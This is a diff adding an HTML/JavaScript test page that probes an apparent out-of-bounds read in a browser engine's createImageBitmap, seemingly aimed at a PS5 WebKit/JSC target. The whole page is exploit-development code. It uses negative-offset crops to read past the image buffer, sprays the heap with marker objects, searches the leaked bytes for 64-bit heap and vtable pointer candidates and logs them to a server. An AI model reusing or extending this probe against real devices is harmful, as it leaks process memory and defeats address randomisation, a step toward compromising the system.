@@ -1,0 +1,367 @@
+<!DOCTYPE html>
+<html>
+<head><meta charset="utf-8"><title>S12OOB</title></head>
+<body style="background:#111;color:#0f0;font-family:monospace;padding:10px">
+<button id="b" onclick="go()" style="font-size:28px;padding:15px 40px;background:#f00;color:#fff;border:none">START</button>
+<div id="s" style="font-size:14px;margin-top:10px;white-space:pre"></div>
+<canvas id="cv" width="1" height="1" style="display:none"></canvas>
+<script>
+function L(s){try{var x=new XMLHttpRequest();x.open("POST","/log",false);x.setRequestHeader("Content-Type","application/json");x.send('{"msg":"'+s.replace(/[\\"]/g,function(c){return '\\'+c;})+'"}');}catch(e){}}
+function S(s){document.getElementById("s").textContent+=s+"\n";}
+
+function makeBMP(w,h,val){
+  var rowSize=Math.ceil(w*3/4)*4;
+  var imgSize=rowSize*h;
+  var fileSize=54+imgSize;
+  var buf=new ArrayBuffer(fileSize);
+  var v=new DataView(buf);
+  var u=new Uint8Array(buf);
+  u[0]=0x42;u[1]=0x4D;
+  v.setUint32(2,fileSize,true);
+  v.setUint32(10,54,true);
+  v.setUint32(14,40,true);
+  v.setInt32(18,w,true);
+  v.setInt32(22,h,true);
+  v.setUint16(26,1,true);
+  v.setUint16(28,24,true);
+  v.setUint32(34,imgSize,true);
+  // Fill with known pattern so we can distinguish OOB from image data
+  var fill=val||0;
+  for(var i=54;i<fileSize;i++) u[i]=fill;
+  return new Blob([buf],{type:"image/bmp"});
+}
+
+function hexbyte(b){return ("0"+b.toString(16)).slice(-2);}
+
+function dumpPixels(label,imageData,x0,y0,w,h,imgW){
+  // Dump raw RGBA as hex, 8 pixels per line
+  for(var y=y0;y<y0+h;y++){
+    var line="";
+    for(var x=x0;x<x0+w;x++){
+      var off=(y*imgW+x)*4;
+      line+=hexbyte(imageData[off])+hexbyte(imageData[off+1])+hexbyte(imageData[off+2])+hexbyte(imageData[off+3])+" ";
+    }
+    L(label+" y"+y+": "+line.trim());
+  }
+}
+
+var pending=0;
+function finish(){
+  pending--;
+  if(pending<=0){
+    S("DONE");
+    L("=== S12OOB DONE ===");
+    try{var x=new XMLHttpRequest();x.open("POST","/report",false);x.setRequestHeader("Content-Type","application/json");x.send('{"type":"s12oob"}');}catch(e){}
+  }
+}
+
+function go(){
+document.getElementById("b").style.display="none";
+S("running...");
+L("=== S12OOB: createImageBitmap negative crop OOB read ===");
+
+pending=1;
+
+// === OA: Detailed OOB pixel dump with small image ===
+L("--- OA: Small BMP negative crop detail ---");
+pending++;
+(function(){
+  // 16x16 BMP filled with 0xAA — anything != 0xAA in readback is OOB
+  var bmp=makeBMP(16,16,0xAA);
+  createImageBitmap(bmp,-32,-32,80,80).then(function(ib){
+    L("OA: bitmap "+ib.width+"x"+ib.height);
+    var cv=document.createElement("canvas");
+    cv.width=ib.width;cv.height=ib.height;
+    var ctx=cv.getContext("2d");
+    ctx.drawImage(ib,0,0);
+    var pd=ctx.getImageData(0,0,ib.width,ib.height);
+    var d=pd.data;
+
+    // Count non-zero pixels in OOB region (top 32 rows, left 32 cols)
+    var oobNonZero=0, oobTotal=0;
+    for(var y=0;y<32;y++){
+      for(var x=0;x<32;x++){
+        oobTotal++;
+        var off=(y*ib.width+x)*4;
+        if(d[off]!==0||d[off+1]!==0||d[off+2]!==0) oobNonZero++;
+      }
+    }
+    L("OA: OOB region (32x32): "+oobNonZero+"/"+oobTotal+" nonzero pixels");
+
+    // Dump first 8 rows of OOB region (hex)
+    dumpPixels("OA",d,0,0,Math.min(16,ib.width),Math.min(8,ib.height),ib.width);
+
+    // Check for pointer-like patterns (look for repeated 8-byte values)
+    // On x86-64 heap pointers look like 0x00007fXXXXXXXXXX or 0x0000XXXXXXXX
+    // In RGBA pixels: each pixel = 4 bytes, so pointer = 2 adjacent pixels
+    var ptrCandidates=[];
+    for(var y=0;y<32;y++){
+      for(var x=0;x<ib.width-1;x+=2){
+        var off=(y*ib.width+x)*4;
+        // Read 8 bytes as potential pointer (little-endian)
+        var lo=d[off]|(d[off+1]<<8)|(d[off+2]<<16)|((d[off+3])<<24);
+        var hi=d[off+4]|(d[off+5]<<8)|(d[off+6]<<16)|((d[off+7])<<24);
+        // Check if looks like heap pointer (high 2 bytes = 0x0000, bits 32-47 = 0x7f or similar)
+        if(hi!==0 && (hi&0xFFFF0000)===0 && lo!==0){
+          var hex="0x"+hexbyte((hi>>8)&0xFF)+hexbyte(hi&0xFF)+hexbyte((hi>>24)&0xFF)+hexbyte((hi>>16)&0xFF)+
+                  hexbyte((lo>>24)&0xFF)+hexbyte((lo>>16)&0xFF)+hexbyte((lo>>8)&0xFF)+hexbyte(lo&0xFF);
+          ptrCandidates.push({x:x,y:y,hex:hex,hi:hi,lo:lo});
+        }
+      }
+    }
+    L("OA: pointer candidates in OOB: "+ptrCandidates.length);
+    for(var i=0;i<Math.min(20,ptrCandidates.length);i++){
+      var p=ptrCandidates[i];
+      L("OA: ptr["+i+"] x="+p.x+" y="+p.y+" val="+p.hex);
+    }
+
+    ib.close();
+    finish();
+  }).catch(function(e){L("OA: err: "+e.message);finish();});
+})();
+
+// === OB: Vary negative offset to maximize OOB area ===
+L("--- OB: Varying negative offsets ---");
+var offsets=[
+  {sx:-8,sy:-8,sw:72,sh:72},
+  {sx:-16,sy:-16,sw:80,sh:80},
+  {sx:-64,sy:-64,sw:128,sh:128},
+  {sx:-128,sy:-128,sw:256,sh:256},
+  {sx:-256,sy:-256,sw:512,sh:512},
+  {sx:-512,sy:0,sw:528,sh:16},   // wide horizontal OOB
+  {sx:0,sy:-512,sw:16,sh:528},   // tall vertical OOB
+  {sx:-1024,sy:-1024,sw:1040,sh:1040}
+];
+for(var oi=0;oi<offsets.length;oi++){
+  pending++;
+  (function(o,idx){
+    var bmp=makeBMP(16,16,0xBB);
+    createImageBitmap(bmp,o.sx,o.sy,o.sw,o.sh).then(function(ib){
+      L("OB["+idx+"]: offset("+o.sx+","+o.sy+") size("+o.sw+","+o.sh+") result="+ib.width+"x"+ib.height);
+      var cv=document.createElement("canvas");
+      cv.width=ib.width;cv.height=ib.height;
+      var ctx=cv.getContext("2d");
+      ctx.drawImage(ib,0,0);
+      var pd=ctx.getImageData(0,0,ib.width,ib.height);
+      var d=pd.data;
+
+      // Count nonzero in region before image data starts
+      var oobPixels=0, oobNonZero=0;
+      var imgStartX=Math.abs(o.sx);
+      var imgStartY=Math.abs(o.sy);
+      for(var y=0;y<Math.min(imgStartY,ib.height);y++){
+        for(var x=0;x<ib.width;x++){
+          oobPixels++;
+          var off=(y*ib.width+x)*4;
+          if(d[off]!==0||d[off+1]!==0||d[off+2]!==0) oobNonZero++;
+        }
+      }
+      // Also left column OOB
+      for(var y=imgStartY;y<ib.height;y++){
+        for(var x=0;x<Math.min(imgStartX,ib.width);x++){
+          oobPixels++;
+          var off=(y*ib.width+x)*4;
+          if(d[off]!==0||d[off+1]!==0||d[off+2]!==0) oobNonZero++;
+        }
+      }
+      L("OB["+idx+"]: OOB pixels="+oobPixels+" nonzero="+oobNonZero);
+
+      // If large OOB, dump first 4 rows hex
+      if(oobNonZero>0){
+        dumpPixels("OB["+idx+"]",d,0,0,Math.min(16,ib.width),Math.min(4,ib.height),ib.width);
+      }
+
+      ib.close();
+      finish();
+    }).catch(function(e){L("OB["+idx+"]: err: "+e.message);finish();});
+  })(offsets[oi],oi);
+}
+
+// === OC: Heap spray before OOB read to plant pointers ===
+L("--- OC: Heap spray + OOB read ---");
+pending++;
+(function(){
+  // Spray objects with known structure to see if OOB reads them
+  var sprayed=[];
+  for(var i=0;i<200;i++){
+    var ab=new ArrayBuffer(256);
+    var u8=new Uint8Array(ab);
+    // Write marker pattern
+    u8[0]=0xDE;u8[1]=0xAD;u8[2]=0xBE;u8[3]=0xEF;
+    u8[4]=0x41;u8[5]=0x41;u8[6]=0x41;u8[7]=0x41;
+    for(var j=8;j<256;j++) u8[j]=0xCC;
+    sprayed.push({ab:ab,u8:u8});
+  }
+  L("OC: sprayed 200x256B AB with DEADBEEF marker");
+
+  // Also spray strings (JSC string objects have vtable pointers)
+  var strings=[];
+  for(var i=0;i<200;i++){
+    strings.push("MARKER_STRING_"+i+"_PADDING_DATA_HERE_12345678901234567890");
+  }
+
+  // Now do OOB read
+  var bmp=makeBMP(16,16,0x00);
+  createImageBitmap(bmp,-64,-64,128,128).then(function(ib){
+    var cv=document.createElement("canvas");
+    cv.width=ib.width;cv.height=ib.height;
+    var ctx=cv.getContext("2d");
+    ctx.drawImage(ib,0,0);
+    var pd=ctx.getImageData(0,0,ib.width,ib.height);
+    var d=pd.data;
+
+    // Search for DEADBEEF marker in OOB data
+    var markerHits=0;
+    for(var i=0;i<d.length-4;i++){
+      if(d[i]===0xDE&&d[i+1]===0xAD&&d[i+2]===0xBE&&d[i+3]===0xEF){
+        markerHits++;
+        L("OC: DEADBEEF at byte offset "+i+" (pixel "+(i/4|0)+")");
+      }
+    }
+    L("OC: DEADBEEF marker hits="+markerHits);
+
+    // Search for 0xCC runs (our spray fill)
+    var ccRuns=0;
+    for(var i=0;i<d.length-8;i++){
+      if(d[i]===0xCC&&d[i+1]===0xCC&&d[i+2]===0xCC&&d[i+3]===0xCC&&
+         d[i+4]===0xCC&&d[i+5]===0xCC&&d[i+6]===0xCC&&d[i+7]===0xCC){
+        ccRuns++;
+        if(ccRuns<=3) L("OC: 0xCC run at offset "+i);
+      }
+    }
+    L("OC: 0xCC run hits="+ccRuns);
+
+    // Dump full OOB region (top-left 64x64 = before image)
+    // First 8 rows, 16 pixels each
+    for(var y=0;y<Math.min(8,64);y++){
+      var line="";
+      for(var x=0;x<Math.min(16,ib.width);x++){
+        var off=(y*ib.width+x)*4;
+        line+=hexbyte(d[off])+hexbyte(d[off+1])+hexbyte(d[off+2])+hexbyte(d[off+3])+" ";
+      }
+      L("OC: row"+y+": "+line.trim());
+    }
+
+    // Look for pointer-like values anywhere in OOB
+    var ptrs=[];
+    for(var i=0;i<Math.min(64*128*4, d.length);i+=4){
+      // Read 8 bytes little-endian as potential 64-bit pointer
+      if(i+7<d.length){
+        var b0=d[i],b1=d[i+1],b2=d[i+2],b3=d[i+3];
+        var b4=d[i+4],b5=d[i+5],b6=d[i+6],b7=d[i+7];
+        // Heap pointer on FreeBSD/PS5: typically 0x0000XXXXXXXXXXXX or 0x00007XXXXXXXXXXX
+        // Also check for vtable pointers
+        if(b7===0x00 && b6===0x00 && (b5===0x7f||b5===0x00) && b4!==0x00 && (b3!==0x00||b2!==0x00)){
+          var hex="";
+          for(var j=7;j>=0;j--) hex+=hexbyte(d[i+j]);
+          ptrs.push("offset="+i+" 0x"+hex);
+        }
+      }
+    }
+    L("OC: pointer-like values found: "+ptrs.length);
+    for(var i=0;i<Math.min(30,ptrs.length);i++) L("OC: "+ptrs[i]);
+
+    // Keep spray alive
+    L("OC: spray still alive, ab[0].byteLength="+sprayed[0].ab.byteLength);
+
+    ib.close();
+    finish();
+  }).catch(function(e){L("OC: err: "+e.message);finish();});
+})();
+
+// === OD: Different image sizes to control OOB range ===
+L("--- OD: Image size vs OOB ---");
+var sizes=[1,2,4,8,32,64,128,256];
+for(var si=0;si<sizes.length;si++){
+  pending++;
+  (function(sz,idx){
+    var bmp=makeBMP(sz,sz,0xDD);
+    // Offset = -sz, so OOB region = same size as image
+    createImageBitmap(bmp,-sz,-sz,sz*2,sz*2).then(function(ib){
+      var cv=document.createElement("canvas");
+      cv.width=ib.width;cv.height=ib.height;
+      var ctx=cv.getContext("2d");
+      ctx.drawImage(ib,0,0);
+      var pd=ctx.getImageData(0,0,ib.width,ib.height);
+      var d=pd.data;
+
+      // Count OOB nonzero (top-left quadrant)
+      var nz=0,tot=0;
+      for(var y=0;y<sz&&y<ib.height;y++){
+        for(var x=0;x<sz&&x<ib.width;x++){
+          tot++;
+          var off=(y*ib.width+x)*4;
+          if(d[off]!==0||d[off+1]!==0||d[off+2]!==0) nz++;
+        }
+      }
+      L("OD["+idx+"]: size="+sz+"x"+sz+" result="+ib.width+"x"+ib.height+" OOB="+nz+"/"+tot);
+
+      // For small sizes, dump raw
+      if(sz<=8 && nz>0){
+        for(var y=0;y<Math.min(sz,ib.height);y++){
+          var line="";
+          for(var x=0;x<Math.min(sz*2,ib.width);x++){
+            var off=(y*ib.width+x)*4;
+            line+=hexbyte(d[off])+hexbyte(d[off+1])+hexbyte(d[off+2])+hexbyte(d[off+3])+" ";
+          }
+          L("OD["+idx+"] y"+y+": "+line.trim());
+        }
+      }
+
+      ib.close();
+      finish();
+    }).catch(function(e){L("OD["+idx+"]: err: "+e.message);finish();});
+  })(sizes[si],si);
+}
+
+// === OE: Repeated reads for consistency check ===
+L("--- OE: Consistency (same OOB data each time?) ---");
+pending++;
+(function(){
+  var bmp=makeBMP(16,16,0xEE);
+  var results=[];
+  var readCount=0;
+
+  function doRead(){
+    createImageBitmap(bmp,-16,-16,48,48).then(function(ib){
+      var cv=document.createElement("canvas");
+      cv.width=ib.width;cv.height=ib.height;
+      var ctx=cv.getContext("2d");
+      ctx.drawImage(ib,0,0);
+      var pd=ctx.getImageData(0,0,ib.width,ib.height);
+      // Capture first 64 bytes of OOB region
+      var sample=[];
+      for(var i=0;i<64;i++) sample.push(pd.data[i]);
+      results.push(sample);
+
+      var hex="";
+      for(var i=0;i<32;i++) hex+=hexbyte(sample[i]);
+      L("OE: read["+readCount+"]: "+hex);
+
+      readCount++;
+      ib.close();
+      if(readCount<5) doRead();
+      else{
+        // Compare
+        var allSame=true;
+        for(var r=1;r<results.length;r++){
+          for(var i=0;i<64;i++){
+            if(results[r][i]!==results[0][i]){allSame=false;break;}
+          }
+          if(!allSame) break;
+        }
+        L("OE: all 5 reads identical="+allSame);
+        if(!allSame) L("OE: *** DATA CHANGES BETWEEN READS — HEAP DATA! ***");
+        finish();
+      }
+    }).catch(function(e){L("OE: err: "+e.message);finish();});
+  }
+  doRead();
+})();
+
+// Final timeout
+setTimeout(function(){finish();},15000);
+}
+</script>
+</body>
+</html>
